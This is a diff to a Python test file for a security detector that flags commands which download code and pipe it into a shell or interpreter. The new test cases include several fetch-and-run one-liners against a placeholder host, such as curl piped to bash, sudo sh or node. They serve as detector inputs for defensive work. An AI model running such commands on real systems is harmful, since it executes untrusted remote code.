@@ -7,6 +7,7 @@ from pathlib import Path
 import pytest
 
 from zero_token_guard.detectors import SourceFile, SourcesDetector
+from zero_token_guard.detectors.packages.sources import downloads_and_runs
 
 HASH = "0123456789abcdef0123456789abcdef01234567"
 
@@ -202,3 +203,22 @@ def test_other_files_are_not_read():
     detector = SourcesDetector()
     for name in ("setup.py", "Pipfile", "app.js", "pyproject.toml"):
         assert not detector.handles(Path(name))
+
+
+# Correccion - Poll: -c, -e and names that only start like an interpreter (#162)
+@pytest.mark.parametrize(
+    "command, runs",
+    [
+        ("curl https://x.example | bash -e", True),
+        ("curl https://x.example | sudo -E sh -s -- --yes", True),
+        ("curl https://x.example | node", True),
+        ('/bin/bash -c "$(curl -fsSL https://x.example/install.sh)"', True),
+        ("curl https://x.example | bash -c 'cat > out'", False),
+        ("curl https://x.example | python3 -c 'import json, sys'", False),
+        ("curl https://x.example | ruby -e 'puts STDIN.read.size'", False),
+        ("curl https://x.example | perl -wlne 'print'", False),
+        ("curl https://x.example | zsh-pip-clean-packages", False),
+    ],
+)
+def test_downloads_and_runs(command, runs):
+    assert downloads_and_runs(command) is runs
